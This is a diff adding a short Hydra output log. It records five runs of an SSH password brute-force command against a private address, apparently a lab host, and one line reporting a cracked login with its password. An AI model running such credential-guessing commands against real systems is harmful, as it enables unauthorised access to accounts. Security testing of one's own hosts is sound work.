@@ -1,0 +1,6 @@
+# Hydra v9.6 run at 2026-11-24 14:34:11 on 10.10.111.8 ssh (hydra -L /home/badre/userlist.txt -P /home/badre/passlist-small.txt -t 4 -o /home/badre/hydra-before.txt ssh://10.10.111.8)
+# Hydra v9.6 run at 2026-11-24 14:36:20 on 10.10.111.8 ssh (hydra -L /home/badre/userlist.txt -P /home/badre/passlist-small.txt -t 4 -o /home/badre/hydra-before.txt ssh://10.10.111.8)
+# Hydra v9.6 run at 2026-11-24 14:38:19 on 10.10.111.8 ssh (hydra -L /home/badre/userlist.txt -P /home/badre/passlist-small.txt -t 4 -o /home/badre/hydra-before.txt ssh://10.10.111.8)
+# Hydra v9.6 run at 2026-11-24 14:39:24 on 10.10.111.8 ssh (hydra -L /home/badre/userlist.txt -P /home/badre/passlist-small.txt -t 4 -o /home/badre/hydra-before.txt ssh://10.10.111.8)
+# Hydra v9.6 run at 2026-11-24 14:43:08 on 10.10.111.8 ssh (hydra -L /home/badre/userlist.txt -P /home/badre/passlist-small.txt -t 2 -W 5 -o /home/badre/hydra-before.txt ssh://10.10.111.8)
+[22][ssh] host: 10.10.111.8   login: badre   password: bb
